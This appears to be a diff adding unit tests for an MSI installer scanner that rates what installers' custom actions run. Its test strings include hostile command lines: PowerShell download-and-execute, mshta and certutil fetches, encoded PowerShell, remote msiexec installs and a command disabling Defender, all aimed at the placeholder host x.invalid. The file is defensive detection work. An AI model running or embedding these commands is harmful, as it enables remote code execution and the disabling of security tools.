@@ -1,0 +1,110 @@
+'use strict';
+// msi-custom-actions.test.js — an MSI is rated for what its custom actions
+// run, not for being an installer. The database is read through _Columns
+// (string pool, column-major tables, 2- or 3-byte string refs, integers
+// with the sign bit flipped), and each action is rated by
+// `_assessCustomAction` / `_assessCommandLine`. The command lines below
+// come from real installers (7-Zip, Python, PowerShell, Zabbix, Tailscale,
+// Firefox, Remote Desktop) and from the inert fixture
+// scripts/misc/generate_msi_custom_action_example.py writes.
+
+const { test } = require('node:test');
+const assert = require('node:assert/strict');
+const fs = require('node:fs');
+const path = require('node:path');
+const { loadModules } = require('../helpers/load-bundle.js');
+
+const ctx = loadModules(
+  ['src/constants.js', 'src/inner-files.js', 'src/renderers/ole-cfb-parser.js', 'src/renderers/msi-renderer.js'],
+  { expose: ['MsiRenderer'] },
+);
+const EX = path.join(__dirname, '..', '..', 'examples');
+const read = rel => fs.readFileSync(path.join(EX, rel));
+const ab = b => b.buffer.slice(b.byteOffset, b.byteOffset + b.byteLength);
+const r = new ctx.MsiRenderer();
+const cmd = (s) => r._assessCommandLine(s);
+
+test('installers\' own command lines are not rated', () => {
+  for (const line of [
+    '"[System64Folder]cmd.exe" /C del /Q /F "[INSTALLFOLDER]zabbix_agentd.log"',          // Zabbix (WixQuietExec64)
+    '"[System64Folder]cmd.exe" /C echo [TLSPSKVALUE]>"[INSTALLFOLDER]psk.key"',
+    '[#python.exe] -m ensurepip -U --default-pip',                                       // Python 3.4
+    '"[VersionFolder]pwsh.exe" -NoProfile -ExecutionPolicy Bypass -File "[VersionFolder]RegisterManifest.ps1"',
+    '[#ClientGui] /uninstallwintun',                                                     // Tailscale
+    'Binary.WrappedExe /S /TaskbarShortcut=[TASKBAR_SHORTCUT]',                          // Firefox
+    '[APPLICATIONFOLDER]msrdcw.exe /uninstall',                                          // Remote Desktop
+    'NET STOP OssecSvc',                                                                 // Wazuh
+    'cmd /c start https://www.example.com/thanks',                                       // a URL opened in the browser
+    'msiexec.exe /x {D5A8C1C4-2E7F-4B67-9B1E-0F8F5D9C1A11} /qn',                         // removing the old version
+    '"[INSTALLDIR]tool.exe" -e ConfigurationProfileDefaultName',                         // -e is not PowerShell's here
+  ]) assert.equal(cmd(line), null, line);
+});
+
+test('download-and-run, encoded PowerShell, temp-folder launches and script hosts are', () => {
+  assert.equal(cmd('powershell -w hidden -c "IEX (New-Object Net.WebClient).DownloadString(\'https://x.invalid/a\')"').severity, 'critical');
+  assert.equal(cmd('mshta https://x.invalid/a.hta').severity, 'critical');
+  assert.equal(cmd('cmd /c certutil -urlcache -split -f http://x.invalid/a.exe a.exe').severity, 'critical');
+  assert.equal(cmd('powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA').severity, 'critical');
+  assert.equal(cmd('"[TempFolder]update.exe" /silent').severity, 'high');
+  assert.equal(cmd('"[SystemFolder]WindowsPowerShell\\v1.0\\powershell.exe" -NoProfile -Command "Set-MpPreference -DisableRealtimeMonitoring $true"').severity, 'high');
+  assert.equal(cmd('mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""calc"":close")').severity, 'high');
+  assert.equal(cmd('msiexec /i https://x.invalid/a.msi /qn').severity, 'critical');
+  // A script file or a DLL entry point through its host: worth a look, the file is what to read.
+  assert.equal(cmd('"[SystemFolder]WindowsPowerShell\\v1.0\\powershell.exe" -NoProfile -File "[INSTALLDIR]x.ps1"').severity, 'medium');
+  assert.equal(cmd('cmd.exe /c rundll32 "[INSTALLDIR]x.dll",Start').severity, 'medium');
+  assert.equal(cmd('cmd /c "[INSTALLDIR]helper.exe" --init').severity, 'medium', 'cmd running a program, not housekeeping');
+});
+
+test('a WiX QuietExec action is rated for the command line its property holds', () => {
+  const rows = [
+    { Action: 'SetRun', Type: 0x33, Source: 'Run', Target: 'powershell -nop -c "iwr https://x.invalid/p.ps1 | iex"' },
+    { Action: 'Run', Type: 0x0C01, Source: 'WixCA', Target: 'WixQuietExec64' },
+  ];
+  const a = r._assessCustomAction(rows[1], { props: new Map(), binaries: new Map(), rows, helperCache: new Map() });
+  assert.equal(a.severity, 'critical');
+  assert.match(a.note, /runs: powershell -nop/);
+  assert.equal(r._assessCustomAction(rows[0], { props: new Map(), binaries: new Map(), rows, helperCache: new Map() }), null,
+    'setting a property runs nothing');
+});
+
+test('script custom actions are medium; a DLL that does not call Windows Installer too', () => {
+  const c = { props: new Map(), binaries: new Map(), rows: [], helperCache: new Map() };
+  assert.equal(r._assessCustomAction({ Action: 'A', Type: 0x0E06, Source: 'InstallerScripts', Target: 'config' }, c).severity, 'medium');
+  // WiX's own helper: a DLL custom action whose Binary is not a PE we can read stays low.
+  assert.equal(r._assessCustomAction({ Action: 'B', Type: 0x0001, Source: 'WixCA', Target: 'WixShellExec' }, c).severity, 'low');
+  const pe = (strings) => {
+    const b = new Uint8Array(4096); b[0] = 0x4D; b[1] = 0x5A;
+    b.set(Buffer.from(strings, 'latin1'), 512);
+    return b;
+  };
+  const ole = { getStream: (raw) => (raw === 'helper' ? pe('KERNEL32.dll\0msi.dll\0MsiGetPropertyW\0') : pe('KERNEL32.dll\0WinExec\0')) };
+  const bins = new Map([['Helper', { rawName: 'helper' }], ['Payload', { rawName: 'payload' }]]);
+  const c2 = { ole, props: new Map(), binaries: bins, rows: [], helperCache: new Map() };
+  assert.equal(r._assessCustomAction({ Action: 'H', Type: 0x0001, Source: 'Helper', Target: 'Check' }, c2).severity, 'low');
+  const bad = r._assessCustomAction({ Action: 'P', Type: 0x0001, Source: 'Payload', Target: 'DllRegisterServer' }, c2);
+  assert.equal(bad.severity, 'medium');
+  assert.match(bad.reason, /does not import msi\.dll/);
+});
+
+test('the fixture database decodes, and its custom actions decide the tier', () => {
+  const f = r.analyzeForSecurity(ab(read('windows-installers/script-custom-action.msi')), 'x.msi');
+  const acts = new Map((f.msiCustomActions || []).map(a => [a.action, a]));
+  assert.deepEqual([...acts.keys()].sort(), ['Cleanup', 'LaunchDropped', 'RunPayload'], 'property sets are not listed');
+  assert.equal(acts.get('RunPayload').severity, 'critical');
+  assert.equal(acts.get('RunPayload').type, '0x0c01');
+  assert.match(acts.get('RunPayload').flags, /Deferred/);
+  assert.equal(acts.get('LaunchDropped').severity, 'high');
+  assert.equal(acts.get('Cleanup').severity, 'medium');
+  assert.equal(acts.get('Cleanup').script, 'VBScript');
+  assert.equal(f.risk, 'critical');
+  // The inline VBScript is a file of its own for the contents scan.
+  const inline = (f._innerFiles || []).find(e => e.path === 'CustomAction.Cleanup.vbs');
+  assert.ok(inline, 'inline script listed');
+  assert.match(Buffer.from(inline.read()).toString('utf8'), /WScript\.Shell/);
+});
+
+test('being an installer is not a verdict: no custom actions, no rating', () => {
+  const f = r.analyzeForSecurity(ab(read('windows-installers/example.msi')), 'e.msi');
+  assert.equal(f.risk, 'low');
+  assert.ok(!f.externalRefs.some(x => ['high', 'critical'].includes(x.severity)));
+});
